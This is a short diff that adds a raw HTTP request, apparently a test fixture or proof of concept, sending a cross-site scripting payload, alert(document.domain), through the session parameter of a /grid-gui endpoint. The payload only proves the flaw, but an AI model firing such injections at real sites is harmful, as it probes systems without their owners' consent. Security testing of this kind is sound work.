@@ -1,0 +1,3 @@
+GET /grid-gui?session=pg=main;pre=Image;g=1;p=zz;lt=1;l=1;ft=1;fn=1;gm=1;f=alert(document.domain);m=0 HTTP/1.0
+X-Test-Headers: Content-Type
+
